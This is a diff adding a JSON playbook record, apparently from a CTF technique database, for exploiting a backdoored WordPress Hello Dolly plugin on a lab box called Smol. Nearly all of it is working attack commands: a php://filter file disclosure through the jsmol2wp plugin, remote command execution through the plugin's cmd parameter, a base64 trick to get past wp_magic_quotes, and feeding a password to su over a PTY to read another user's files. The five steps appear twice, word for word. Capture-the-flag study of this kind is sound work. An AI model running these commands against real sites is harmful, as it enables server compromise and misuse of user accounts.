@@ -1,0 +1,411 @@
+{
+  "schema_version": "1.0",
+  "record_scope": "technique",
+  "search_visibility": "technique",
+  "aliases": [],
+  "related_techniques": [],
+  "required_evidence": [],
+  "prerequisite_checks": [],
+  "tool_details": [],
+  "expected_results": {
+    "success_criteria": [],
+    "artifacts": [],
+    "confidence": ""
+  },
+  "failure_modes": [],
+  "difficulty_rationale": "",
+  "estimated_time": {
+    "min_minutes": 0,
+    "max_minutes": 0,
+    "notes": ""
+  },
+  "secrets_policy": {
+    "scope": "technique",
+    "contains_live_secrets": false,
+    "redaction": "flags,credentials,tokens,private_keys",
+    "challenge_context_ref": ""
+  },
+  "challenge_context": {},
+  "quality_flags": [
+    "missing_required_evidence",
+    "missing_estimated_time"
+  ],
+  "id": "wordpress-backdoor-cmd-wp-magic-quotes-bypass",
+  "technique_id": "TECH-345684656C5B8AE9",
+  "name": "WordPress backdoored plugin RCE with wp_magic_quotes bypass",
+  "category": "web",
+  "schema_category": "",
+  "subcategory": "wordpress",
+  "platform": "WordPress on Linux",
+  "difficulty": "medium",
+  "os": "",
+  "services": [],
+  "technologies": [
+    "WordPress",
+    "PHP",
+    "Bash",
+    "PAM"
+  ],
+  "description": "A modified WordPress plugin (for example a backdoored Hello Dolly) can hide eval(base64_decode(...)) that runs system($_GET['cmd']). WordPress calls wp_magic_quotes() on request data, so quotes and backslashes in the command are escaped and naive quoted commands fail. Use quote-free base64 payloads and a PTY wrapper for su.",
+  "concept": "Turn a backdoored WordPress plugin into reliable command execution and interactive credential use.",
+  "objective": "Turn a backdoored WordPress plugin into reliable command execution and interactive credential use.",
+  "prerequisites": [],
+  "indicators": [
+    "modified plugin source",
+    "eval(base64_decode(...))",
+    "system($_GET[...])",
+    "admin page returns command output"
+  ],
+  "flag_method": {
+    "method": "Decode the plugin backdoor, execute quote-free base64 payloads, and pivot with su over a PTY.",
+    "location": "WordPress web root and user home directories",
+    "format": "PREFIX{placeholder_body}"
+  },
+  "lessons_learned": [
+    "wp_magic_quotes() escapes $_GET, so quotes in system() commands are not reliable.",
+    "Base64-encoding a script avoids all quote/backslash issues in the HTTP parameter.",
+    "su reads from the controlling terminal and can discard early input; script -qec plus a delayed password solves this."
+  ],
+  "negative_results": [],
+  "source": {
+    "repository": "local",
+    "author": "ctf-hunter session",
+    "retrieved_at": "2026-12-02"
+  },
+  "source_urls": [],
+  "source_repository": "local",
+  "author": "ctf-hunter session",
+  "license": "",
+  "verification": {
+    "status": "tested",
+    "tested": true,
+    "notes": "Validated live on Smol: the Hello Dolly eval ran id as www-data, the base64 workaround executed scripts, and a delayed password through script -qec successfully ran su as another user.",
+    "evidence": "Command output from the backdoored plugin and a successful su session. No live flags or passwords are stored here.",
+    "method": "",
+    "independent": false,
+    "reproduced_at": "",
+    "evidence_level": "",
+    "reviewer": "",
+    "updated_at": "2026-12-02T18:45:16.036024+00:00"
+  },
+  "validation_status": "partially_verified",
+  "validation_notes": "Validated live on Smol: the Hello Dolly eval ran id as www-data, the base64 workaround executed scripts, and a delayed password through script -qec successfully ran su as another user. Command output from the backdoored plugin and a successful su session. No live flags or passwords are stored here.",
+  "when": {
+    "signals": [
+      "WordPress admin access",
+      "plugin with obfuscated eval",
+      "cmd parameter executes but quoted commands fail"
+    ],
+    "services": [
+      "http"
+    ],
+    "os": "linux",
+    "not_for": []
+  },
+  "steps": [
+    {
+      "id": "find",
+      "order": 1,
+      "phase": "recon",
+      "title": "Locate the backdoor in plugin source",
+      "action": "Inspect active plugins for eval/base64/system. A file disclosure or the plugin editor can reveal the modified file.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "curl -s 'http://TARGET/wp-content/plugins/jsmol2wp/php/jsmol.php?isform=true&call=getRawDataFromDatabase&query=php://filter/resource=../../hello.php' | grep -n 'eval\\|base64'",
+      "commands": [
+        {
+          "shell": "curl -s 'http://TARGET/wp-content/plugins/jsmol2wp/php/jsmol.php?isform=true&call=getRawDataFromDatabase&query=php://filter/resource=../../hello.php' | grep -n 'eval\\|base64'",
+          "description": "",
+          "expected": "An eval(base64_decode(...)) line."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "An eval(base64_decode(...)) line.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Enumerate plugins and compare hashes against upstream releases.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "decode",
+      "order": 2,
+      "phase": "analysis",
+      "title": "Decode the payload and find the parameter",
+      "action": "Base64-decode the eval payload and identify the GET parameter used by system().",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "python3 -c \"import base64,re; s=open('hello.php').read(); print(base64.b64decode(re.search(r\\\"base64_decode\\\\('([^']+)\\\"\\\",s).group(1)).decode())\"",
+      "commands": [
+        {
+          "shell": "python3 -c \"import base64,re; s=open('hello.php').read(); print(base64.b64decode(re.search(r\\\"base64_decode\\\\('([^']+)\\\"\\\",s).group(1)).decode())\"",
+          "description": "",
+          "expected": "if (isset($_GET['cmd'])) { system($_GET['cmd']); }"
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "if (isset($_GET['cmd'])) { system($_GET['cmd']); }",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Decode manually with echo BASE64 | base64 -d.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "trigger",
+      "order": 3,
+      "phase": "exploit",
+      "title": "Trigger a simple command",
+      "action": "Request an authenticated admin page with the cmd parameter; output appears where the plugin renders.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "curl -s -b cookies.txt 'http://TARGET/wp-admin/index.php?cmd=id' | grep -o 'uid=[^<]*'",
+      "commands": [
+        {
+          "shell": "curl -s -b cookies.txt 'http://TARGET/wp-admin/index.php?cmd=id' | grep -o 'uid=[^<]*'",
+          "description": "",
+          "expected": "uid=33(www-data) ..."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "uid=33(www-data) ...",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Try any admin page that fires admin_notices, such as edit.php.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "quote-free",
+      "order": 4,
+      "phase": "exploit",
+      "title": "Bypass wp_magic_quotes with base64",
+      "action": "WordPress escapes quotes in $_GET, breaking quoted arguments. Write the payload to a file via base64 so the request contains no quotes or backslashes, then execute the file.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "B64=$(printf '%s' '#!/bin/bash\nid\n' | base64 -w0); curl -s -b cookies.txt -G 'http://TARGET/wp-admin/index.php' --data-urlencode \"cmd=echo $B64|base64 -d>/tmp/x; chmod +x /tmp/x; /tmp/x\"",
+      "commands": [
+        {
+          "shell": "B64=$(printf '%s' '#!/bin/bash\nid\n' | base64 -w0); curl -s -b cookies.txt -G 'http://TARGET/wp-admin/index.php' --data-urlencode \"cmd=echo $B64|base64 -d>/tmp/x; chmod +x /tmp/x; /tmp/x\"",
+          "description": "",
+          "expected": "Command output without quote-related shell errors."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Command output without quote-related shell errors.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use only quote-free commands, or hex/octal escapes.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "pty-su",
+      "order": 5,
+      "phase": "post",
+      "title": "Use su through a PTY with a delayed password",
+      "action": "su needs a terminal and may flush input sent before the prompt. script -qec allocates a PTY; delay the password so it arrives after the prompt.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "printf '%s' '#!/bin/bash\nsu - TARGET_USER -c \"id; cat /home/TARGET_USER/user.txt\"\n' | base64 -w0 > /tmp/b64; curl -s -b cookies.txt -G 'http://TARGET/wp-admin/index.php' --data-urlencode \"cmd=echo $(cat /tmp/b64)|base64 -d>/tmp/x; chmod +x /tmp/x; (sleep 3; echo PASSWORD)|script -qec /tmp/x /dev/null\"",
+      "commands": [
+        {
+          "shell": "printf '%s' '#!/bin/bash\nsu - TARGET_USER -c \"id; cat /home/TARGET_USER/user.txt\"\n' | base64 -w0 > /tmp/b64; curl -s -b cookies.txt -G 'http://TARGET/wp-admin/index.php' --data-urlencode \"cmd=echo $(cat /tmp/b64)|base64 -d>/tmp/x; chmod +x /tmp/x; (sleep 3; echo PASSWORD)|script -qec /tmp/x /dev/null\"",
+          "description": "",
+          "expected": "The su prompt followed by the target user's id and file contents."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "The su prompt followed by the target user's id and file contents.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use expect or a Python pty script if script is unavailable.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "find",
+      "order": 1,
+      "phase": "recon",
+      "title": "Locate the backdoor in plugin source",
+      "action": "Inspect active plugins for eval/base64/system. A file disclosure or the plugin editor can reveal the modified file.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "curl -s 'http://TARGET/wp-content/plugins/jsmol2wp/php/jsmol.php?isform=true&call=getRawDataFromDatabase&query=php://filter/resource=../../hello.php' | grep -n 'eval\\|base64'",
+      "commands": [
+        {
+          "shell": "curl -s 'http://TARGET/wp-content/plugins/jsmol2wp/php/jsmol.php?isform=true&call=getRawDataFromDatabase&query=php://filter/resource=../../hello.php' | grep -n 'eval\\|base64'",
+          "description": "",
+          "expected": "An eval(base64_decode(...)) line."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "An eval(base64_decode(...)) line.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Enumerate plugins and compare hashes against upstream releases.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "decode",
+      "order": 2,
+      "phase": "analysis",
+      "title": "Decode the payload and find the parameter",
+      "action": "Base64-decode the eval payload and identify the GET parameter used by system().",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "python3 -c \"import base64,re; s=open('hello.php').read(); print(base64.b64decode(re.search(r\\\"base64_decode\\\\('([^']+)\\\"\\\",s).group(1)).decode())\"",
+      "commands": [
+        {
+          "shell": "python3 -c \"import base64,re; s=open('hello.php').read(); print(base64.b64decode(re.search(r\\\"base64_decode\\\\('([^']+)\\\"\\\",s).group(1)).decode())\"",
+          "description": "",
+          "expected": "if (isset($_GET['cmd'])) { system($_GET['cmd']); }"
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "if (isset($_GET['cmd'])) { system($_GET['cmd']); }",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Decode manually with echo BASE64 | base64 -d.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "trigger",
+      "order": 3,
+      "phase": "exploit",
+      "title": "Trigger a simple command",
+      "action": "Request an authenticated admin page with the cmd parameter; output appears where the plugin renders.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "curl -s -b cookies.txt 'http://TARGET/wp-admin/index.php?cmd=id' | grep -o 'uid=[^<]*'",
+      "commands": [
+        {
+          "shell": "curl -s -b cookies.txt 'http://TARGET/wp-admin/index.php?cmd=id' | grep -o 'uid=[^<]*'",
+          "description": "",
+          "expected": "uid=33(www-data) ..."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "uid=33(www-data) ...",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Try any admin page that fires admin_notices, such as edit.php.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "quote-free",
+      "order": 4,
+      "phase": "exploit",
+      "title": "Bypass wp_magic_quotes with base64",
+      "action": "WordPress escapes quotes in $_GET, breaking quoted arguments. Write the payload to a file via base64 so the request contains no quotes or backslashes, then execute the file.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "B64=$(printf '%s' '#!/bin/bash\nid\n' | base64 -w0); curl -s -b cookies.txt -G 'http://TARGET/wp-admin/index.php' --data-urlencode \"cmd=echo $B64|base64 -d>/tmp/x; chmod +x /tmp/x; /tmp/x\"",
+      "commands": [
+        {
+          "shell": "B64=$(printf '%s' '#!/bin/bash\nid\n' | base64 -w0); curl -s -b cookies.txt -G 'http://TARGET/wp-admin/index.php' --data-urlencode \"cmd=echo $B64|base64 -d>/tmp/x; chmod +x /tmp/x; /tmp/x\"",
+          "description": "",
+          "expected": "Command output without quote-related shell errors."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Command output without quote-related shell errors.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use only quote-free commands, or hex/octal escapes.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "pty-su",
+      "order": 5,
+      "phase": "post",
+      "title": "Use su through a PTY with a delayed password",
+      "action": "su needs a terminal and may flush input sent before the prompt. script -qec allocates a PTY; delay the password so it arrives after the prompt.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "printf '%s' '#!/bin/bash\nsu - TARGET_USER -c \"id; cat /home/TARGET_USER/user.txt\"\n' | base64 -w0 > /tmp/b64; curl -s -b cookies.txt -G 'http://TARGET/wp-admin/index.php' --data-urlencode \"cmd=echo $(cat /tmp/b64)|base64 -d>/tmp/x; chmod +x /tmp/x; (sleep 3; echo PASSWORD)|script -qec /tmp/x /dev/null\"",
+      "commands": [
+        {
+          "shell": "printf '%s' '#!/bin/bash\nsu - TARGET_USER -c \"id; cat /home/TARGET_USER/user.txt\"\n' | base64 -w0 > /tmp/b64; curl -s -b cookies.txt -G 'http://TARGET/wp-admin/index.php' --data-urlencode \"cmd=echo $(cat /tmp/b64)|base64 -d>/tmp/x; chmod +x /tmp/x; (sleep 3; echo PASSWORD)|script -qec /tmp/x /dev/null\"",
+          "description": "",
+          "expected": "The su prompt followed by the target user's id and file contents."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "The su prompt followed by the target user's id and file contents.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use expect or a Python pty script if script is unavailable.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "curl",
+    "python3",
+    "base64",
+    "script"
+  ],
+  "playbook_type": "technique",
+  "success_count": 2,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-12-02T18:45:16.036423+00:00",
+  "updated_at": "2026-12-02T18:45:16.095187+00:00"
+}
